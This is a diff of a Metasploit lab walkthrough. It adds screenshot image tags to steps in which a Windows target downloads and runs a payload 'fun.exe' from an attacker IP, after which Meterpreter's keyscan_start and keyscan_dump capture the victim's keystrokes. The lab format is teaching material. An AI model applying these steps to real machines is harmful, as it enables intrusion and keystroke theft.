@@ -79,12 +79,14 @@ On the target Windows machine, open a Web browser and open this URL, replacing t
 http://192.168.1.2/fun.exe  ( Replace IP address appropriately)
 The file "fun.exe" downloads. 
 ## OUTPUT:
-apache
+<img width="800" height="600" alt="apache" src="https://github.com/user-attachments/assets/57552dac-6152-4691-9914-76e3abd2bb25" />
+
 
 
 Bypass any warning boxes, double-click the file, and allow it to run.
 ## OUTPUT:
-dialog
+<img width="800" height="600" alt="dialog" src="https://github.com/user-attachments/assets/0fb1dd66-4ddd-487d-97c2-f11f417aeb88" />
+
 
 
 On kali/parrot give the command exploit
@@ -121,6 +123,9 @@ keyscan_start	Begins capturing keys typed in the target. On the Windows target, 
 ## OUTPUT:
 
 ![13-ex06](img/13-ex06.png)
+
+<img width="800" height="600" alt="notepad" src="https://github.com/user-attachments/assets/cf348e2f-bfbb-4f6d-b7de-b858165a858b" />
+
 
 
 keyscan_dump	Shows the keystrokes captured so far
